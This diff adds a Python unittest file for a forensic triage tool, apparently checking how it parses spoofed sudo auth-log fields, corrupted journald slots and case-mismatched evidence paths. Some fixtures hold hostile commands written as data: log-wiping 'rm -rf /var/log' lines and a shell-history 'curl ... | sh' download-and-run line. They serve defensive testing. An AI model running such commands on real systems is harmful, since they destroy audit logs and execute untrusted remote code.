@@ -1,0 +1,108 @@
+"""Review of hunt 8 (Linux and macOS): sudo lines read more than one way, journald slots, unpacked log limits,
+evidence names on a case-insensitive disk, macOS crontabs and at-job here-documents."""
+
+from __future__ import annotations
+
+import os
+import struct
+import tempfile
+import unittest
+from pathlib import Path
+
+from rapidtriage.artifacts.journald import JournaldProvider
+from rapidtriage.artifacts.linux import (
+    LinuxSystemArtifactsProvider,
+    auth_log_risk_flags,
+    parse_auth_log_line,
+)
+from rapidtriage.artifacts.linux_units import in_root
+from tests.test_journald import make_journal
+
+
+def write(path: Path, data: str | bytes) -> Path:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_bytes(data.encode() if isinstance(data, str) else data)
+    return path
+
+
+class _Evidence(unittest.TestCase):
+    def setUp(self) -> None:
+        holder = tempfile.TemporaryDirectory()
+        self.addCleanup(holder.cleanup)
+        self.root = Path(holder.name)
+
+
+class SudoReadingsTests(unittest.TestCase):
+    """R-01: " ; TTY=" in the arguments is no refusal reason, and " ; USER=" in the folder picks no run-as user."""
+
+    def test_fake_fields_in_the_arguments(self) -> None:
+        row = parse_auth_log_line(
+            "2024-05-01T10:00:00+00:00 web sudo: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; "
+            "COMMAND=/bin/sh -c rm -rf /var/log ; TTY=pts/9 ; PWD=/ ; USER=nobody ; COMMAND=/usr/bin/true"
+        )
+        self.assertEqual(
+            (row["event_type"], row["denied_reason"], row["run_as"], row["cwd"], row["command"]),
+            ("sudo-command", "", "root", "/home/alice",
+             "/bin/sh -c rm -rf /var/log ; TTY=pts/9 ; PWD=/ ; USER=nobody ; COMMAND=/usr/bin/true"),
+        )
+        self.assertNotIn("sudo_fields_ambiguous", row)
+
+    def test_user_key_in_the_folder_leaves_the_run_as_user_open(self) -> None:
+        row = parse_auth_log_line(
+            "2024-05-01T10:00:00+00:00 web sudo: alice : TTY=pts/0 ; PWD=/tmp/a ; USER=nobody ; COMMAND=/bin/true ; b ; "
+            "USER=root ; COMMAND=/bin/rm -rf /var/log"
+        )
+        self.assertEqual((row["run_as"], row["cwd"]), ("", ""))
+        self.assertEqual(row["run_as_candidates"], ["nobody", "root"])
+        self.assertEqual(row["cwd_candidates"], ["/tmp/a", "/tmp/a ; USER=nobody ; COMMAND=/bin/true ; b"])
+        self.assertEqual(row["command"], "/bin/true ; b ; USER=root ; COMMAND=/bin/rm -rf /var/log")
+        self.assertIn("sudo-fields-ambiguous", auth_log_risk_flags(row))
+
+    def test_refusal_reasons_stay(self) -> None:
+        for reason in ("user NOT in sudoers", "3 incorrect password attempts"):
+            row = parse_auth_log_line(
+                f"May  1 10:00:00 web sudo: bob : {reason} ; TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/id"
+            )
+            self.assertEqual((row["event_type"], row["denied_reason"], row["run_as"]), ("sudo-denied", reason, "root"))
+
+
+class JournalBackwardSlotTests(_Evidence):
+    """R-02: slots going backwards to non-entries are left out themselves; they do not outvote intact entries."""
+
+    def test_run_of_backward_slots_inside_an_entry(self) -> None:
+        path = self.root / "var/log/journal/m/system.journal"
+        path.parent.mkdir(parents=True)
+        data, offsets = make_journal([[f"MESSAGE=entry {i}".encode()] for i in range(1, 11)])
+        first = offsets["entries"][0]
+        for step, slot in enumerate(range(4, 9), 1):
+            struct.pack_into("<Q", data, offsets["arrays"][slot] + 24, first + 8 * step)
+        path.write_bytes(bytes(data))
+        rows = list(JournaldProvider().collect(self.root))
+        shown = [row.details["fields"]["MESSAGE"] for row in rows if row.artifact_type == "linux-journald-entry"]
+        self.assertEqual(shown, [f"entry {i}" for i in (1, 2, 3, 4, 10)])
+        issues = [row.details for row in rows if row.artifact_type == "linux-journald-diagnostic"]
+        self.assertEqual(sorted(row["reference_offset"] for row in issues),
+                         [offsets["arrays"][slot] + 24 for slot in range(4, 9)])
+
+
+class ExactNameTests(_Evidence):
+    """R-04: a link or a passwd home differing only in case from an evidence folder is not that folder."""
+
+    def test_wrong_case_link_and_home(self) -> None:
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\nwww:x:33:33::/Var/WWW:/bin/bash\n")
+        write(self.root / "var/www/.bash_history", "curl http://198.51.100.1/x | sh\n")
+        write(self.root / "opt/app/app.service", "[Service]\nExecStart=/opt/app/run\n")
+        units = self.root / "etc/systemd/system"
+        units.mkdir(parents=True)
+        os.symlink("/OPT/App/app.service", units / "app.service")
+        os.symlink("/opt/app/app.service", units / "good.service")
+        self.assertIsNone(in_root(self.root, units / "app.service"))
+        self.assertEqual(in_root(self.root, units / "good.service"), self.root / "opt/app/app.service")
+        rows = list(LinuxSystemArtifactsProvider().collect(self.root))
+        services = {row.details.get("unit_name") for row in rows if row.artifact_type == "linux-systemd-service"}
+        self.assertEqual(services, {"good.service"})
+        self.assertEqual([row for row in rows if row.artifact_type == "linux-shell-history"], [])
+
+
+if __name__ == "__main__":
+    unittest.main()
